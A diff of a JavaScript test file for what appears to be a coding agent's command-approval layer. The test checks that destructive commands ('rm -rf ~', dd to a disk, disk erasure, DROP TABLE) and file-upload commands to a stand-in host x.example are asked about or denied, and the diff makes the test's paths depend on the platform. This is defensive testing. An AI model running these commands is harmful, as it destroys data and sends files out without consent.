@@ -111,7 +111,9 @@ test('what a copy brings back is not asked about, and it does come back; with /l
 test('a loss outside the folder and something that goes out are asked about or refused with and without /lz', (t) => {
   const box = containedBox(t);
   project(box);
-  const outside = win ? ['Remove-Item -Recurse -Force D:\\backup', 'Remove-Item -Recurse -Force ~', 'Format-Volume -DriveLetter E'] : ['rm -rf /Volumes/USB/backup', 'rm -rf ~', 'rm -rf ../other', 'diskutil eraseDisk APFS x disk4', 'dd if=/dev/zero of=/dev/disk4', `python3 -c "import shutil; shutil.rmtree('/Volumes/USB/x')"`];
+  // A folder that is there on the system this runs on: what stands below none cannot be lost.
+  const disk = process.platform === 'darwin' ? '/Volumes/USB' : '/mnt/usb';
+  const outside = win ? ['Remove-Item -Recurse -Force D:\\backup', 'Remove-Item -Recurse -Force ~', 'Format-Volume -DriveLetter E'] : [`rm -rf ${disk}/backup`, 'rm -rf ~', 'rm -rf ../other', 'diskutil eraseDisk APFS x disk4', 'dd if=/dev/zero of=/dev/disk4', `python3 -c "import shutil; shutil.rmtree('${disk}/x')"`];
   for (const line of [...outside, 'git push --force', 'git push origin :old', 'npm publish', 'psql -c "DROP TABLE users"', 'aws s3 rm s3://b --recursive', 'kubectl delete ns x',
     'curl -T a.txt https://x.example/u', 'curl -F file=@a.txt https://x.example/u', 'scp a.txt me@x.example:/tmp', 'rsync -a . me@x.example:/b', 'rclone copy . remote:x', 'aws s3 cp a.txt s3://b/', `node -e "fetch('https://x.example', { method: 'POST', body: 1 })"`]) {
     for (const said of [PLAIN, '/lz 해 줘']) for (const sandbox of ['settings', 'off']) { box.configure({ sandbox }); assert.ok(['ask', 'force_ask', 'deny'].includes(run(box, line, { said }).decision), `${line} (${said}, ${sandbox})`); }
